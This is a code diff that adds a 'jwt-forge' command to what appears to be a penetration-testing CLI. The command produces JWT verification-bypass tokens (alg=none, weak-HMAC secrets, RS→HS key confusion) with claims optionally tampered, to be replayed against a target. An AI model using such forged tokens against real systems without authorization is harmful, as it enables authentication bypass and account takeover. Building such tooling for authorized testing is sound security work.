@@ -775,6 +775,53 @@ def jwt_audit_cmd(
     console.print()
 
 
+@app.command("jwt-forge")
+def jwt_forge_cmd(
+    token: str = typer.Argument(..., help="A JWT to forge bypass variants from."),
+    secret: list[str] = typer.Option(None, "--secret", help="HS secret(s) to try (repeatable)."),
+    pubkey: Path = typer.Option(None, "--pubkey", help="PEM public key for RS→HS key confusion."),
+    claim: list[str] = typer.Option(None, "--claim", help="Tamper a claim as key=value (repeatable)."),
+) -> None:
+    """Mint JWT verification-bypass variants (alg=none, weak-HMAC, RS→HS key
+    confusion), optionally tampering claims. Prints the forged tokens to replay
+    against the target (as an OPTIC PoC). Produces tokens only — sends nothing.
+    """
+    from .auth.jwt_forge import forge_variants
+
+    claims: dict = {}
+    for c in claim or []:
+        if "=" in c:
+            k, v = c.split("=", 1)
+            # best-effort typing: true/false/int stay useful in claims
+            if v.lower() in ("true", "false"):
+                claims[k] = v.lower() == "true"
+            elif v.lstrip("-").isdigit():
+                claims[k] = int(v)
+            else:
+                claims[k] = v
+    pem = None
+    if pubkey is not None:
+        if not pubkey.exists():
+            console.print(f"[red]pubkey not found: {pubkey}[/red]")
+            raise typer.Exit(code=1)
+        pem = pubkey.read_text(encoding="utf-8")
+
+    variants = forge_variants(token, public_key_pem=pem, secrets=tuple(secret) if secret else None,
+                              claims=claims or None)
+    if not variants:
+        console.print("[dim]not a JWT, or nothing to forge.[/dim]")
+        return
+    if claims:
+        console.print(f"[cyan]tampered claims:[/cyan] {claims}")
+    for label, tok in variants:
+        console.print(f"\n[bold]{label}[/bold]")
+        console.print(f"  {tok}")
+    console.print(
+        f"\n[dim]{len(variants)} variant(s). Swap into Authorization: Bearer and replay "
+        "through OPTIC; a 2xx/authorized response confirms the bypass.[/dim]\n"
+    )
+
+
 def engage_kill_switch(session_dir: Path, filename: str = "STOP") -> Path:
     """Create the sender's kill-switch file in a session dir. The running
     agent's PocSender checks for this file before every send and halts the
